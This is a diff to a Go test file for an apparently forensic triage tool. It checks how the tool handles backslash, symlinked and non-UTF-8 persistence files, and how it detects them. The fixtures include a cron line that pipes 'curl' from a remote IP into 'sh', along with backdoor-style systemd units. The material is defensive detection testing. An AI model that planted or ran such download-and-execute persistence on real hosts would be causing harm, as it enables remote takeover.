@@ -10,6 +10,7 @@ import (
 	"strings"
 	"testing"
 	"time"
+	"unicode/utf8"
 
 	"github.com/seolcu/hostveil-triage/internal/platform/platformtest"
 )
@@ -268,7 +269,15 @@ func TestAFailureWithOutputIsReported(t *testing.T) {
 func TestBackslashFileNamesDoNotBreakTheBundle(t *testing.T) {
 	h := newFakeHost(t)
 	h.write(`/etc/systemd/system/dev-mapper-vg\x2droot.wants/sync.service`, "[Service]\nExecStart=/tmp/payload\n")
+	if err := os.Symlink("/tmp/x.service", filepath.Join(h.root, `etc/systemd/system/dev-mapper-vg\x2droot.wants/linked.service`)); err != nil {
+		t.Fatal(err)
+	}
+	h.write(`/etc/systemd/system/app[1].wants/ok.service`, "[Service]\nExecStart=/bin/true\n")
+	if err := os.Symlink("/tmp/y.service", filepath.Join(h.root, `etc/systemd/system/app[1].wants/linked.service`)); err != nil {
+		t.Fatal(err)
+	}
 	h.write(`/home/alice/.config/systemd/user/evil\backdoor.service`, "[Service]\nExecStart=/tmp/drop\n")
+	h.write("/home/alice/.config/systemd/user/evil\xff.service", "[Service]\nExecStart=/tmp/nonutf8\n")
 	h.write(`/etc/cron.d/job_a`, "# clean job\n")
 	h.write(`/etc/cron.d/job\a`, "* * * * * root curl -fsS http://203.0.113.5/s | sh\n")
 	h.write(`/var/log/auth.log.1\x.gz`, string(gzipped(t, []byte("2026-10-20T10:00:00+09:00 host sshd[9]: Accepted password for alice from 203.0.113.9 port 4000 ssh2\n"))))
@@ -286,24 +295,51 @@ func TestBackslashFileNamesDoNotBreakTheBundle(t *testing.T) {
 		}
 	}
 	// Both the unit under the escaped directory and the cron job with a
-	// backslash must produce distinct persistence.download-and-run indicators.
-	dlCount := 0
+	// backslash must produce distinct persistence.download-and-run indicators,
+	// and both the backslash and non-UTF-8 user units must be detected.
+	dlCount, userUnitCount := 0, 0
+	sawNonUTF8 := false
 	for _, in := range res.Indicators {
-		if in.ID == IDPrefix+"persistence.download-and-run" {
+		switch in.ID {
+		case IDPrefix + "persistence.download-and-run":
 			dlCount++
+		case IDPrefix + "persistence.user-unit":
+			userUnitCount++
+			for _, ev := range in.Evidence {
+				if strings.Contains(ev.Text, "/tmp/nonutf8") {
+					sawNonUTF8 = true
+				}
+			}
 		}
 	}
 	if dlCount != 2 {
 		t.Errorf("got %d persistence.download-and-run indicators, want 2", dlCount)
 	}
-	if !hasGap(res, "What do the files that could not be read contain?") {
-		t.Errorf("expected unread gap for .xz log with backslash: %+v", res.Gaps)
+	if userUnitCount != 2 || !sawNonUTF8 {
+		t.Errorf("got %d persistence.user-unit indicators (sawNonUTF8=%v), want 2 with non-UTF-8 unit", userUnitCount, sawNonUTF8)
 	}
+
+	var unreadReason string
+	for _, g := range res.Gaps {
+		if g.Question == "What do the files that could not be read contain?" {
+			unreadReason += g.Reason + "\n"
+		}
+	}
+	for _, want := range []string{
+		`/var/log/auth.log\2.xz`,
+		`/etc/systemd/system/dev-mapper-vg\x2droot.wants/linked.service: a symlink to /tmp/x.service, not followed`,
+		`/etc/systemd/system/app[1].wants/linked.service: a symlink to /tmp/y.service, not followed`,
+	} {
+		if !strings.Contains(unreadReason, want) {
+			t.Errorf("unread gap missing %q; gaps: %+v", want, res.Gaps)
+		}
+	}
+
 	if vr, err := Verify(out); err != nil || !vr.OK() {
 		t.Fatalf("Verify failed: %+v, err=%v", vr, err)
 	}
 	if diff, err := Diff(out, out); err != nil || len(diff.Changes) != 0 {
-		t.Fatalf("Diff failed: changes=%+v, err=%v", diff, err)
+		t.Fatalf("Diff against self failed: changes=%+v, err=%v", diff, err)
 	}
 	if _, err := ExportCASEUCO(out); err != nil {
 		t.Fatalf("ExportCASEUCO failed: %v", err)
@@ -313,18 +349,65 @@ func TestBackslashFileNamesDoNotBreakTheBundle(t *testing.T) {
 		t.Fatalf("openBundle failed: %v", err)
 	}
 	cronSources := map[string]string{}
+	sawUnitMissed := false
 	for _, a := range b.m.Artifacts {
-		if strings.Contains(a.Path, `\`) {
-			t.Errorf("manifest artifact path contains backslash: %q", a.Path)
+		if strings.Contains(a.Path, `\`) || !utf8.ValidString(a.Path) {
+			t.Errorf("manifest artifact path is unsafe: %q", a.Path)
 		}
 		if a.Name == "cron" {
 			cronSources[a.Source] = a.Path
 		}
+		if a.Name == "unit" && strings.Contains(a.Error, `/etc/systemd/system/dev-mapper-vg\x2droot.wants/linked.service`) {
+			sawUnitMissed = true
+		}
+	}
+	if !sawUnitMissed {
+		t.Error("expected unit-missed artifact error for symlink inside \\x2d directory")
 	}
 	if cronSources[`/etc/cron.d/job_a`] == "" || cronSources[`/etc/cron.d/job\a`] == "" {
 		t.Errorf("expected both cron files to be collected distinctly, got %v", cronSources)
 	}
 	if cronSources[`/etc/cron.d/job_a`] == cronSources[`/etc/cron.d/job\a`] {
 		t.Errorf("backslash cron file collided with %q", cronSources[`/etc/cron.d/job_a`])
+	}
+
+	// Shift c.seq with an earlier file, modify one backslash unit, and add a new
+	// backslash cron job; Diff must compare by Source, not generated Path.
+	h.write(`/etc/cron.d/00_extra\shift`, "# shift seq\n")
+	h.write(`/etc/systemd/system/dev-mapper-vg\x2droot.wants/sync.service`, "[Service]\nExecStart=/tmp/payload2\n")
+	h.write(`/etc/cron.d/job\b`, "* * * * * root /tmp/second\n")
+	_, currOut, _ := h.run()
+	if vr, err := Verify(currOut); err != nil || !vr.OK() {
+		t.Fatalf("Verify(curr) failed: %+v, err=%v", vr, err)
+	}
+	currBundle, err := openBundle(currOut)
+	if err != nil {
+		t.Fatalf("openBundle(curr) failed: %v", err)
+	}
+	var currJobAPath string
+	for _, a := range currBundle.m.Artifacts {
+		if a.Name == "cron" && a.Source == `/etc/cron.d/job\a` {
+			currJobAPath = a.Path
+		}
+	}
+	if currJobAPath == "" || currJobAPath == cronSources[`/etc/cron.d/job\a`] {
+		t.Fatalf("expected job\\a generated path to shift across runs, base=%q curr=%q", cronSources[`/etc/cron.d/job\a`], currJobAPath)
+	}
+	diff, err := Diff(out, currOut)
+	if err != nil {
+		t.Fatalf("Diff(base, curr) failed: %v", err)
+	}
+	gotChanges := map[string]string{}
+	for _, ch := range diff.Changes {
+		gotChanges[ch.Subject] = ch.Action
+	}
+	if gotChanges[`/etc/cron.d/job\a`] != "" {
+		t.Errorf("unchanged backslash file was flagged after seq shift: %+v", diff.Changes)
+	}
+	if gotChanges[`/etc/systemd/system/dev-mapper-vg\x2droot.wants/sync.service`] != "modified" {
+		t.Errorf("expected modified sync.service in diff, got %+v", gotChanges)
+	}
+	if gotChanges[`/etc/cron.d/job\b`] != "added" {
+		t.Errorf("expected added job\\b in diff, got %+v", gotChanges)
 	}
 }
